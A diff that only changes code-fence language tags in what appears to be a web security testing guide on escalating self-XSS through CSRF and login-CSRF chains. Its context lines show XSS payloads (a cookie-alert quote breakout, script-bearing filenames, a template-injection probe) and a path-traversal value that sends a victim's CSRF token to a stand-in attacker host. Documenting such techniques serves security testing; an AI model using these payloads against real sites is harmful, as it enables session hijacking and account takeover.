@@ -27,7 +27,7 @@ Four escalation variants:
 
 ### Detection Checklist
 
-```
+```text
 1. Find any self-XSS (payload fires only for submitter)
 2. Test same endpoint for CSRF:
    - Remove CSRF token → server accepts?
@@ -54,7 +54,7 @@ single-quote breakout).
 
 **Payload:**
 
-```
+```text
 Victim'-alert(document.cookie)-'
 ```
 
@@ -82,7 +82,7 @@ missing → attacker forces victim's browser to upload malicious filename.
 
 **Payload filenames:**
 
-```
+```html
 <img src=x onerror=alert(document.domain)>.csv
 "><script>alert(document.domain)</script>.png
 {{7*7}}.pdf
@@ -164,7 +164,7 @@ authenticated user → attacker's nonce satisfies server-side validation.
 
 ### Attack Flow
 
-```
+```text
 1. Victim visits attacker's page
 2. Login CSRF → victim authenticated as attacker on target.example.com
 3. Redirect to vulnerable endpoint with attacker's user_id and nonce:
@@ -193,7 +193,7 @@ Origin check only validates domain — XSS on trusted domain bypasses it.
 
 ### CSRF Token Exfiltration via Path Traversal
 
-```
+```text
 # If app makes GET /verify/<CODE> with x-csrf-token header:
 /?code=../redirect?url=https://attacker.example.com
 → x-csrf-token sent to attacker in request headers
